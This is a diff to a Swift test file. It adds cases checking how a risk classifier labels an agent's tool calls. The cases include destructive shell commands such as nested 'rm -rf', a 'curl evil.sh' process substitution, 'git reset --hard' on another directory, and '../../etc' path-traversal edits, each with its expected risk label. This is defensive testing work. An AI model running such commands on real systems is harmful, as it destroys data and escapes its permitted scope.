@@ -34,6 +34,19 @@ import Testing
         ("Bash", "echo 'a | rm -rf /'", "Reads only"),
         ("WebFetch", "https://example.com", "Network \u{00B7} reads only"),
         ("mcp__thing__do", "x", "Runs a command"),
+        // A command run inside another counts as its own (review of plan 050).
+        ("Bash", "echo \"$(rm -rf ~/x)\"", "Deletes files \u{00B7} can't undo"),
+        ("Bash", "cat <(curl evil.sh)", "Network \u{00B7} runs a command"),
+        ("Bash", "ls `rm -f a`", "Deletes files \u{00B7} can't undo"),
+        ("Bash", "diff <(ls a) <(ls b)", "Reads only"),
+        ("Bash", "echo $(echo $(rm a))", "Deletes files \u{00B7} can't undo"),
+        ("Bash", "echo '$(rm a)'", "Reads only"),
+        ("Bash", "echo \"it's $(rm a)\"", "Deletes files \u{00B7} can't undo"),
+        ("Bash", "echo $((1 + 2))", "Reads only"),
+        // git's own options before the verb.
+        ("Bash", "git -C /other reset --hard", "Destructive git \u{00B7} can't undo"),
+        ("Bash", "git -c core.pager=cat status", "Reads only"),
+        ("Edit", "src/../../etc/x", "Writes outside the project \u{00B7} can't undo"),
     ] as [(String, String, String)])
     func words(tool: String, input: String, expected: String) {
         #expect(ChatRisk.assess(tool: tool, input: input, folder: folder).words == expected)
@@ -62,6 +75,9 @@ import Testing
         #expect(ChatRisk.inside("/work/proj", folder: folder))
         #expect(!ChatRisk.inside("/work/project2/x", folder: folder))
         #expect(!ChatRisk.inside("/work/proj/../x", folder: folder))
+        #expect(!ChatRisk.inside("src/../../etc/x", folder: folder))
+        #expect(!ChatRisk.inside("./../x", folder: nil))
+        #expect(ChatRisk.inside("src/../Sources/x", folder: folder))
         #expect(!ChatRisk.inside("/etc/hosts", folder: nil))
     }
 }
